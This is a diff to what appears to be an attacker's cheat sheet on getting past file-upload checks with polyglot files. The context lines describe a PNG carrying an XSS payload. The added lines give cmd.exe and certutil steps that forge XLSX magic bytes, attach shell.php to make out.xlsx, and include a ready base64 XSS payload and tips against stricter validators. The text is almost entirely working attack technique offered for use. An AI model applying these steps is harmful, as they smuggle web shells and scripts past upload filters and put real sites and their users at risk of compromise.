@@ -16,3 +16,14 @@ file          -> PNG image data, 1 x 1, 8-bit gray+alpha, non-interlaced
 mime_content_type() -> image/png ; getimagesize() -> width=1 height=1 image/png
 # tEXt copy survives validators that only rewind-parse; trailing copy survives
 # dumb cat/include XSS sinks. Swap payload per context (<svg/onload=...> etc.)
+
+## XLSX magic-bytes polyglot via cmd.exe only (verified 2026-12-23)
+# xlsx = zip -> magic 50 4b 03 04; cmd echo can't emit 03/04 -> certutil -decode a .b64 file
+#   echo UEsDBA==> hdr.b64
+#   certutil -decode hdr.b64 hdr.bin
+#   copy /b hdr.bin + shell.php out.xlsx          (copy /b, never /a - truncates at 1A)
+# ready-made full payload (header + <script>alert('XSS')</script>):
+#   UEsDBDxzY3JpcHQ+YWxlcnQoJ1hTUycpPC9zY3JpcHQ+
+# verify: certutil -encodehex out.xlsx chk.txt 4  -> first row '50 4b 03 04'
+# header-only stub beats magic sniffers only; for parse-the-workbook validators
+# rebuild the real-zip versions (php.xlsx / cmd_real.xlsx structure) with python zipfile.
